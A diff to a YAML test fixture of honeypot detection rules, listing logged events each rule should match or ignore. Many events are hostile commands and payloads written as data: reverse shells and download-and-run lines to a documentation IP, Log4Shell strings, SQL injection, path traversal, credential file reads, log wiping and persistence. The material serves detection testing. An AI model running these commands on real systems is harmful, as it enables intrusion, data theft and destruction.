@@ -1,3 +1,5 @@
+# "decoys" stands for one event per decoy listed, with the protocol of each. The match events of a
+# rule must cover exactly the decoys of its category.
 MLS001:
   match:
     - {protocol: telnet, action: uname -a, kind: command, user: root, cve: CVE-2026-24061}
@@ -15,15 +17,21 @@ MLS002:
 
 MLS003:
   match:
-    - {protocol: ftp, action: LIST, user: share}
     - {protocol: ftp, action: PUT /malware.sh (10 bytes), user: share}
     - {protocol: ftp, action: GET /secret.txt (failed), user: share}
     - {protocol: ftp, action: DELETE malware.sh, user: share}
     - {protocol: ftp, action: RMDIR backup, user: share}
+    - {protocol: ftp, action: PUT x.php (refused), user: share}
+    - {protocol: ftp, action: RENAME TO x.php, user: share}
+    - {protocol: ftp, action: MKDIR test, user: share}
+    - {protocol: ftp, action: SITE CHMOD 777 x, user: share}
   ignore:
     - {protocol: ftp, action: Connection established}
     - {protocol: ftp, action: CD backup, user: share}
     - {protocol: http, action: GET, path: /}
+    - {protocol: ftp, action: LIST, user: share}
+    - {protocol: ftp, action: CD budget, user: share}
+    - {protocol: ftp, action: CD listing, user: share}
 
 MLS004:
   match:
@@ -34,10 +42,12 @@ MLS004:
 
 MLS005:
   match:
-    - {protocol: http, action: GET, path: /products, status: 404}
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: /products, status: 404}
     - {protocol: http, action: GET, path: /appsettings.json, status: 404}
     - {protocol: http, action: GET, path: /login.jsp, status: 404}
     - {protocol: http, action: GET, path: /index.jsf, status: 404}
+    - {protocol: http, action: GET, path: "/wp-login.php?x=.css", status: 404}
+    - {protocol: http, action: GET, path: /old/app.js, status: 404}
   ignore:
     - {protocol: http, action: GET, path: /assets/style.css, status: 200}
     - {protocol: http, action: GET, path: /assets/app.js, status: 200}
@@ -45,20 +55,31 @@ MLS005:
     - {protocol: http, action: GET, path: /assets/app.js.map, status: 200}
     - {protocol: http, action: GET, path: /favicon.ico, status: 200}
     - {protocol: http, action: id, kind: command, cve: CVE-2021-41773}
+    - {protocol: http, action: GET, path: /assets/app.js, status: 304}
+    - {protocol: http, action: Login failed, path: /login, user: admin, status: 401}
+    - {protocol: http, action: GET, path: /_next/static/media/font.woff2, status: 206}
 
 MLS006:
   match:
     - {protocol: http, action: GET, path: /wp-login.php, status: 404}
-    - {protocol: http, action: GET, path: /.env, status: 404}
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: /.env, status: 404}
     - {protocol: http, action: GET, path: /.git/config, status: 404}
+    - {protocol: http, action: GET, path: /dump.sql, status: 404}
+    - {protocol: http, action: GET, path: /.vscode/sftp.json, status: 404}
+    - {protocol: http, action: GET, path: /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php, status: 404}
+    - {protocol: http, action: POST, path: /boaform/admin/formLogin, status: 404}
   ignore:
     - {protocol: http, action: GET, path: /index.html, status: 200}
+    - {protocol: http, action: GET, path: /products, status: 200}
 
 MLS007:
   match:
     - {protocol: modbus, action: Write request - Write Single Register}
+    - {protocol: modbus, action: Unknown request - Function 22}
   ignore:
     - {protocol: modbus, action: Read request - Read Holding Registers}
+    - {protocol: modbus, action: Unknown request - Function 17}
+    - {protocol: modbus, action: Connection established}
 
 MLS008:
   match:
@@ -71,9 +92,16 @@ MLS009:
   match:
     - {protocol: ssh, action: "curl http://198.51.100.200/x.sh | sh", kind: command, user: user}
     - {protocol: ssh, action: whoami, kind: command, user: user}
+    - {protocol: ssh, action: id, kind: command, user: user}
+    - {protocol: ssh, action: "uname -a; id", kind: command, user: user}
+    - {protocol: ssh, action: tftp -g -r x 198.51.100.200, kind: command, user: user}
+    - {protocol: ssh, action: ip a, kind: command, user: user}
   ignore:
     - {protocol: ssh, action: ls -la, kind: command, user: user}
     - {protocol: telnet, action: whoami, kind: command, user: user}
+    - {protocol: ssh, action: ls -la /home/david, kind: command, user: user}
+    - {protocol: ssh, action: cat valid.txt, kind: command, user: user}
+    - {protocol: ssh, action: unzip a.zip, kind: command, user: user}
 
 MLS010:
   match:
@@ -84,22 +112,29 @@ MLS010:
 
 MLS011:
   match:
-    - {protocol: telnet, action: Login successful, user: user}
+    - {decoys: [telnet, cve-2026-24061], action: Login successful, user: user}
+    - {protocol: telnet, action: Root login successful, user: root}
   ignore:
     - {protocol: telnet, action: Login failed, user: user}
     - {protocol: telnet, action: echo successful, kind: command, user: user}
+    - {protocol: telnet, action: Root login successful, user: root, cve: CVE-2026-24061}
 
 MLS012:
   match:
     - {protocol: http, action: GET, path: /nmaplowercheck1780308240, status: 404}
     - {protocol: http, action: GET, path: /, user-agent: Mozilla/5.0 (compatible; Nmap Scripting Engine)}
     - {protocol: ssh, action: Login failed, user: nmap}
+    - {decoys: [cve-2021-41773, cve-2025-55182, mcp], action: GET, path: /nmaplowercheck1780308240, status: 404}
+    - {decoys: [ftp, telnet, cve-2026-24061, mysql, redis], action: Login failed, user: nmap}
+    - {protocol: mqtt, action: Client disconnected, user: nmap}
   ignore:
     - {protocol: http, action: GET, path: /, user-agent: Mozilla/5.0}
+    - {protocol: ssh, action: File dropped, path: /tmp/nmap, kind: file, file_type: elf-x86_64, size: 900}
+    - {protocol: ssh, action: nmap 198.51.100.0/24, kind: command, user: user}
 
 MLS013:
   match:
-    - {protocol: telnet, action: Login failed, user: root}
+    - {decoys: [telnet, cve-2026-24061], action: Login failed, user: root}
   ignore:
     - {protocol: telnet, action: Login successful, user: user}
     - {protocol: telnet, action: echo Login failed, kind: command, user: user}
@@ -108,17 +143,23 @@ MLS014:
   match:
     - {protocol: mqtt, action: 'Publish to "cmd/x" (5 bytes)', user: bot1}
     - {protocol: mqtt, action: 'Subscribe to "#"', user: bot1}
+    - {protocol: mqtt, action: 'Subscribe to "home/#"', user: bot1}
+    - {protocol: mqtt, action: 'Subscribe to "+/+/state"', user: bot1}
   ignore:
     - {protocol: mqtt, action: 'Subscribe to "home/temperature"', user: bot1}
     - {protocol: mqtt, action: Client connected}
+    - {protocol: mqtt, action: 'Subscribe to "home/publish"', user: bot1}
+    - {protocol: mqtt, action: 'Subscribe to "$SYS/#"', user: bot1}
 
 MLS015:
   match:
-    - {protocol: telnet, action: /bin/busybox MIRAI, kind: command, user: user}
+    - {decoys: [telnet, cve-2026-24061], action: /bin/busybox MIRAI, kind: command, user: user}
     - {protocol: telnet, action: "cat /etc/passwd; wget http://198.51.100.200/m", kind: command, user: user}
+    - {protocol: telnet, action: id, kind: command, user: user}
   ignore:
     - {protocol: telnet, action: ls -la, kind: command, user: user}
     - {protocol: ssh, action: whoami, kind: command, user: user}
+    - {protocol: telnet, action: ls /video, kind: command, user: user}
 
 MLS016:
   match:
@@ -147,8 +188,11 @@ MLS018:
 MLS019:
   match:
     - {protocol: ssh, action: ./artex --help, kind: command, user: user}
-    - {protocol: http, action: GET, path: /, user-agent: artex/1.0}
-    - {protocol: ftp, action: Login failed, user: artex}
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: /, user-agent: artex/1.0}
+    - {decoys: [ssh, ftp, telnet, cve-2026-24061, mysql, redis], action: Login failed, user: artex}
+    - {protocol: mqtt, action: Client disconnected, user: ArtexProbe}
+    - {decoys: [ssh, ftp], action: File dropped, path: /tmp/artex-probe-12345, kind: file, file_type: text, size: 4}
+    - {protocol: ftp, action: PUT /artex-probe-12345.txt (4 bytes), user: share}
   ignore:
     - {protocol: ssh, action: ls /var/tmp, kind: command, user: user}
     - {protocol: http, action: GET, path: /, user-agent: Mozilla/5.0}
@@ -156,31 +200,42 @@ MLS019:
 MLS020:
   match:
     - {protocol: ssh, action: curl http://abc.oast.fun, kind: command, user: user}
-    - {protocol: http, action: GET, path: "/?x=http://abc.interact.sh", status: 200}
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: "/?x=http://abc.interact.sh", status: 200}
+    - {decoys: [ssh, ftp, telnet, cve-2026-24061, mysql, redis], action: Login failed, user: x.abc.oast.me}
+    - {protocol: mqtt, action: 'Publish to "abc.oast.live" (5 bytes)', user: bot1}
+    - {protocol: http, action: POST, path: /, status: 405, body: "url=https://webhook.site/abc"}
   ignore:
     - {protocol: ssh, action: curl http://198.51.100.200/x, kind: command, user: user}
+    - {protocol: ssh, action: bash interact.sh, kind: command, user: user}
+    - {protocol: http, action: GET, path: /toast.menu, status: 404}
+    - {protocol: http, action: GET, path: "/?u=http://iceye.io", status: 200}
 
 MLS021:
   match:
-    - {protocol: ssh, action: ./chisel client 198.51.100.200:8080 R:socks, kind: command, user: user}
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182, mysql, redis], action: ./chisel client 198.51.100.200:8080 R:socks, kind: command, user: user}
+    - {decoys: [ssh, ftp], action: File dropped, path: /tmp/fscan, kind: file, file_type: elf-x86_64, size: 900}
   ignore:
     - {protocol: http, action: GET, path: /chisel, status: 404}
     - {protocol: ssh, action: ls -la, kind: command, user: user}
+    - {protocol: mcp, action: 'search_files {"text": "chisel"}', kind: command, status: 200}
 
 MLS022:
   match:
-    - {protocol: ssh, action: curl https://api.openai.com/v1/models, kind: command, user: user}
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182], action: curl https://api.openai.com/v1/models, kind: command}
   ignore:
     - {protocol: http, action: GET, path: /api.openai.com, status: 404}
     - {protocol: ssh, action: curl https://example.com, kind: command, user: user}
+    - {protocol: mysql, action: "SELECT 'api.openai.com'", kind: command}
 
 MLS023:
   match:
-    - {protocol: http, action: GET, path: "/?id=1;EXEC%20xp_cmdshell('id')", status: 200}
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: "/?id=1;EXEC%20xp_cmdshell('id')", status: 200}
     - {protocol: http, action: GET, path: "/?id=1%20INTO%20OUTFILE%20'/tmp/x'", status: 200}
+    - {protocol: http, action: POST, path: /search, status: 405, body: "q=1';+EXEC+xp_cmdshell+'id'"}
   ignore:
     - {protocol: http, action: GET, path: "/?id=1", status: 200}
     - {protocol: http, action: echo outfile, kind: command, cve: CVE-2021-41773}
+    - {protocol: http, action: POST, path: /search, status: 405, body: q=shoes}
 
 MLS024:
   match:
@@ -201,10 +256,12 @@ MLS026:
     - {protocol: mcp, action: initialize, path: /mcp, status: 200}
     - {protocol: mcp, action: tools/list, path: /mcp, status: 200}
     - {protocol: mcp, action: server/discover, path: /mcp, status: 200}
+    - {protocol: mcp, action: resources/list, path: /mcp, status: 200}
   ignore:
     - {protocol: mcp, action: 'read_file {"path": "initialize"}', kind: command, status: 200}
     - {protocol: http, action: GET, path: /initialize, status: 404}
     - {protocol: mcp, action: Stream opened, path: /sse, status: 200}
+    - {protocol: mcp, action: notifications/initialized, path: /mcp, status: 202}
 
 MLS027:
   match:
@@ -216,14 +273,14 @@ MLS027:
 MLS028:
   match:
     - {protocol: ssh, action: Login successful with user, user: svc-report, kind: bait, bait: svc-report}
-    - {protocol: ftp, action: Login failed, user: svc-report, kind: bait, bait: svc-report}
+    - {decoys: [ftp, http, telnet, cve-2026-24061, mysql, redis], action: Login failed, user: svc-report, kind: bait, bait: svc-report}
   ignore:
     - {protocol: mcp, action: read_file, kind: command, status: 200, bait: svc-report}
     - {protocol: ssh, action: Login failed with user, user: bait}
 
 MLS029:
   match:
-    - {protocol: http, action: GET, path: /.cursor/mcp.json, status: 404}
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: /.cursor/mcp.json, status: 404}
     - {protocol: http, action: GET, path: /mcp.json, status: 404}
     - {protocol: http, action: GET, path: /.claude/settings.json, status: 404}
   ignore:
@@ -236,9 +293,13 @@ MLS030:
     - {protocol: ssh, action: File dropped, path: /tmp/x, kind: file, file_type: elf-x86_64, size: 900}
     - {protocol: ftp, action: File dropped, path: /up/run.sh, kind: file, file_type: script, size: 20}
     - {protocol: telnet, action: File dropped, path: /tmp/a.exe, kind: file, file_type: pe, size: 20}
+    - {protocol: mysql, action: File dropped, path: /usr/lib/mysql/plugin/x.so, kind: file, file_type: elf-x86_64, size: 900}
+    - {protocol: ssh, action: File dropped, path: /tmp/run.sh, kind: file, file_type: text, size: 20}
   ignore:
     - {protocol: ssh, action: File dropped, path: /tmp/elf.txt, kind: file, file_type: text, size: 20}
     - {protocol: ssh, action: echo file_type:elf, kind: command}
+    - {protocol: ssh, action: File dropped, path: /home/user/.ssh/authorized_keys, kind: file, file_type: text, size: 20}
+    - {protocol: ssh, action: File dropped, path: /home/user/.python_history, kind: file, file_type: text, size: 20}
 
 MLS031:
   match:
@@ -276,6 +337,8 @@ MLS035:
     - {protocol: redis, action: config set stop-writes-on-bgsave-error no, kind: command}
     - {protocol: redis, action: 'EVAL "return 1" 0', kind: command}
     - {protocol: redis, action: HSET h a 1, kind: command}
+    - {protocol: redis, action: SETEX a 10 b, kind: command}
+    - {protocol: redis, action: DEL a, kind: command}
   ignore:
     - {protocol: redis, action: PING, kind: command}
     - {protocol: redis, action: INFO, kind: command}
@@ -283,6 +346,7 @@ MLS035:
     - {protocol: redis, action: client setinfo LIB-NAME redis-py, kind: command}
     - {protocol: redis, action: CLIENT SETNAME probe, kind: command}
     - {protocol: mysql, action: SET NAMES utf8, kind: command}
+    - {protocol: redis, action: KEYS *, kind: command}
 
 MLS036:
   match:
@@ -292,18 +356,181 @@ MLS036:
     - {protocol: mysql, action: "SELECT 0x7f45 INTO DUMPFILE '/usr/lib/mysql/plugin/x.so'", kind: command}
     - {protocol: mysql, action: CREATE FUNCTION sys_eval RETURNS STRING SONAME 'x.so', kind: command}
     - {protocol: mysql, action: "SET GLOBAL general_log_file='/var/www/html/a.php'", kind: command}
+    - {protocol: redis, action: ACL SETUSER x on >pw ~* +@all, kind: command}
+    - {protocol: mysql, action: "ALTER USER root IDENTIFIED BY 'x'", kind: command}
   ignore:
     - {protocol: redis, action: SLAVEOF NO ONE, kind: command}
     - {protocol: redis, action: CONFIG GET dir, kind: command}
     - {protocol: mysql, action: select * from users, kind: command}
     - {protocol: http, action: GET, path: "/?q=INTO OUTFILE"}
+    - {protocol: mysql, action: "SHOW VARIABLES LIKE 'general_log_file'", kind: command}
+    - {protocol: mysql, action: SET NAMES utf8, kind: command}
 
 MLS037:
   match:
     - {protocol: mysql, action: DROP DATABASE `app`, kind: command}
     - {protocol: mysql, action: "INSERT INTO README VALUES ('send 0.01 BTC to')", kind: command}
     - {protocol: redis, action: FLUSHALL, kind: command}
+    - {protocol: mysql, action: DELETE FROM customers, kind: command}
   ignore:
     - {protocol: mysql, action: SHOW DATABASES, kind: command}
     - {protocol: redis, action: DBSIZE, kind: command}
     - {protocol: ssh, action: redis-cli flushall, kind: command}
+    - {protocol: mysql, action: 'SELECT * FROM customers', kind: command}
+
+MLS038:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182, mysql, redis], action: "./xmrig -o stratum+tcp://pool.example.com:3333", kind: command}
+    - {decoys: [ssh, ftp], action: File dropped, path: /tmp/xmrig, kind: file, file_type: elf-x86_64, size: 900}
+  ignore:
+    - {protocol: ssh, action: ls /tmp, kind: command, user: user}
+    - {protocol: http, action: GET, path: /xmrig, status: 404}
+    - {protocol: mcp, action: 'search_files {"text": "xmrig"}', kind: command, status: 200}
+
+MLS039:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182, mysql, redis], action: "bash -i >& /dev/tcp/198.51.100.200/4444 0>&1", kind: command}
+    - {protocol: ssh, action: "rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 198.51.100.200 4444 >/tmp/f", kind: command, user: user}
+    - {protocol: ssh, action: nc -e /bin/sh 198.51.100.200 4444, kind: command, user: user}
+    - {protocol: ssh, action: "python3 -c 'import socket; s=socket.socket()'", kind: command, user: user}
+  ignore:
+    - {protocol: ssh, action: ssh -i key user@198.51.100.200, kind: command, user: user}
+    - {protocol: ssh, action: nc -zv 198.51.100.200 22, kind: command, user: user}
+    - {protocol: http, action: GET, path: /dev/tcp/, status: 404}
+
+MLS040:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182], action: "echo ssh-rsa AAAA >> ~/.ssh/authorized_keys", kind: command}
+    - {protocol: ssh, action: "(crontab -l; echo x) | crontab -", kind: command, user: user}
+    - {protocol: ssh, action: "echo -e 'a\nb\nb' | passwd", kind: command, user: user}
+    - {decoys: [ssh, ftp], action: File dropped, path: /home/user/.ssh/authorized_keys, kind: file, file_type: text, size: 100}
+  ignore:
+    - {protocol: ssh, action: crontab -l, kind: command, user: user}
+    - {protocol: ssh, action: cat /etc/passwd, kind: command, user: user}
+    - {protocol: redis, action: config set dir /var/spool/cron, kind: command}
+
+MLS041:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182], action: history -c, kind: command}
+    - {protocol: ssh, action: unset HISTFILE, kind: command, user: user}
+    - {protocol: ssh, action: rm -rf /var/log/*, kind: command, user: user}
+    - {protocol: ssh, action: cat /dev/null > ~/.bash_history, kind: command, user: user}
+    - {protocol: ssh, action: iptables -F, kind: command, user: user}
+  ignore:
+    - {protocol: ssh, action: "tail /var/log/syslog 2>/dev/null", kind: command, user: user}
+    - {protocol: ssh, action: cat ~/.bash_history, kind: command, user: user}
+    - {protocol: ssh, action: iptables -L, kind: command, user: user}
+
+MLS042:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182], action: cat /proc/1/cgroup, kind: command}
+    - {protocol: ssh, action: ls /.dockerenv, kind: command, user: user}
+    - {protocol: ssh, action: systemd-detect-virt, kind: command, user: user}
+  ignore:
+    - {protocol: ssh, action: cat /proc/cpuinfo, kind: command, user: user}
+    - {protocol: http, action: GET, path: /honeypot, status: 404}
+
+MLS043:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182], action: "/bin/busybox wget http://198.51.100.200/x.mips", kind: command}
+    - {protocol: telnet, action: /bin/busybox MIRAI, kind: command, user: user}
+    - {protocol: telnet, action: 'echo -ne "\x7f\x45\x4c\x46" > .x', kind: command, user: user}
+    - {decoys: [ssh, telnet, ftp], action: File dropped, path: /tmp/x.arm7, kind: file, file_type: elf-arm, size: 900}
+  ignore:
+    - {protocol: telnet, action: /bin/busybox ls, kind: command, user: user}
+    - {protocol: http, action: GET, path: /x.mips, status: 404}
+
+MLS044:
+  match:
+    - {decoys: [ssh, telnet, cve-2026-24061, cve-2021-41773, cve-2025-55182], action: cat ~/.aws/credentials, kind: command}
+    - {protocol: ssh, action: cat .env, kind: command, user: user}
+    - {protocol: ssh, action: "find / -name id_rsa", kind: command, user: user}
+    - {protocol: ssh, action: "grep -ri password /var/www", kind: command, user: user}
+  ignore:
+    - {protocol: ssh, action: "python3 -c 'import os; print(os.environ)'", kind: command, user: user}
+    - {protocol: ssh, action: grep root /etc/passwd, kind: command, user: user}
+    - {protocol: http, action: GET, path: /.aws/credentials, status: 404}
+
+MLS045:
+  match:
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: /, status: 200, user-agent: '${jndi:ldap://198.51.100.200/a}'}
+    - {decoys: [ssh, ftp, telnet, cve-2026-24061, mysql, redis], action: Login failed, user: '${jndi:ldap://198.51.100.200/a}'}
+    - {protocol: mqtt, action: Client disconnected, user: '${jndi:ldap://198.51.100.200/a}'}
+    - {protocol: http, action: GET, path: "/?x=${${lower:j}ndi:ldap://198.51.100.200/a}", status: 200}
+    - {protocol: http, action: GET, path: "/?x=%24%7Bjndi%3Aldap%3A%2F%2F198.51.100.200%2Fa%7D", status: 200}
+  ignore:
+    - {protocol: http, action: GET, path: /jndi, status: 404}
+    - {protocol: ssh, action: "echo ${HOME}", kind: command, user: user}
+
+MLS046:
+  match:
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: "/?file=../../../../etc/passwd", status: 200}
+    - {protocol: http, action: GET, path: "/?file=..%2f..%2fwin.ini", status: 200}
+    - {protocol: http, action: GET, path: "/?page=php://filter/resource=index", status: 200}
+    - {protocol: http, action: POST, path: /, status: 405, body: '<!ENTITY x SYSTEM "file:///etc/hostname">'}
+  ignore:
+    - {protocol: http, action: GET, path: /icons/.%2e/.%2e/etc/passwd, status: 200, cve: CVE-2021-41773}
+    - {protocol: http, action: GET, path: /a..b, status: 404}
+    - {protocol: ssh, action: cat ../x, kind: command, user: user}
+
+MLS047:
+  match:
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: "/?id=1%20UNION%20ALL%20SELECT%201,2", status: 200}
+    - {protocol: http, action: GET, path: "/?id=1'%20AND%20SLEEP(5)", status: 200}
+    - {protocol: http, action: GET, path: "/?id=1", status: 200, user-agent: sqlmap/1.7}
+    - {protocol: http, action: Login failed, path: /login, user: "admin' or '1'='1", status: 401}
+    - {protocol: http, action: POST, path: /search, status: 405, body: "q=1%27+OR+1=1"}
+  ignore:
+    - {protocol: http, action: GET, path: /select, status: 404}
+    - {protocol: http, action: Login failed, path: /login, user: o'orion, status: 401}
+    - {protocol: mysql, action: SELECT 1 UNION SELECT 2, kind: command}
+
+MLS048:
+  match:
+    - {decoys: [http, cve-2021-41773, cve-2025-55182, mcp], action: GET, path: "/shell?cd+/tmp;wget+http://198.51.100.200/x.sh", status: 404}
+    - {protocol: http, action: POST, path: /apply.cgi, status: 404, body: "ip=;curl+http://198.51.100.200/x|sh"}
+    - {protocol: http, action: GET, path: "/index.php?s=/index/think%5Capp/invokefunction&function=call_user_func_array", status: 404}
+  ignore:
+    - {protocol: http, action: GET, path: /shell, status: 404}
+    - {protocol: http, action: GET, path: /, status: 200, user-agent: curl/8.5.0}
+    - {protocol: http, action: POST, path: /cgi-bin/.%2e/.%2e/bin/sh, status: 200, cve: CVE-2021-41773}
+
+MLS049:
+  match:
+    - {protocol: modbus, action: Read request - Read Holding Registers}
+    - {protocol: modbus, action: Read request - Read Device Identification}
+    - {protocol: modbus, action: Unknown request - Function 17}
+  ignore:
+    - {protocol: modbus, action: Write request - Write Single Register}
+    - {protocol: modbus, action: Unknown request - Malformed frame}
+    - {protocol: modbus, action: Connection established}
+
+MLS050:
+  match:
+    - {protocol: mcp, action: 'read_file {"path": "../../etc/passwd"}', kind: command, status: 200}
+    - {protocol: mcp, action: 'read_file {"path": ".env"}', kind: command, status: 200}
+    - {protocol: mcp, action: 'run_query {"sql": "DROP TABLE customers"}', kind: command, status: 200}
+  ignore:
+    - {protocol: mcp, action: 'read_file {"path": "inventory.ini"}', kind: command, status: 200}
+    - {protocol: mcp, action: 'run_query {"sql": "SELECT * FROM customers"}', kind: command, status: 200}
+    - {protocol: ssh, action: cat ../../etc/passwd, kind: command, user: user}
+
+MLS051:
+  match:
+    - {protocol: mysql, action: 'SELECT user, authentication_string FROM mysql.user', kind: command}
+    - {protocol: mysql, action: "SELECT LOAD_FILE('/etc/passwd')", kind: command}
+  ignore:
+    - {protocol: mysql, action: SELECT @@version_comment LIMIT 1, kind: command}
+    - {protocol: mysql, action: SHOW DATABASES, kind: command}
+
+MLS052:
+  match:
+    - {protocol: redis, action: KEYS *, kind: command}
+    - {protocol: redis, action: SCAN 0, kind: command}
+    - {protocol: redis, action: GET session:1, kind: command}
+    - {protocol: redis, action: MONITOR, kind: command}
+  ignore:
+    - {protocol: redis, action: INFO server, kind: command}
+    - {protocol: redis, action: CONFIG GET dir, kind: command}
+    - {protocol: redis, action: 'SET x "* * * * * wget http://198.51.100.201/i.sh"', kind: command}
+    - {protocol: redis, action: "Command refused: KEYS *"}
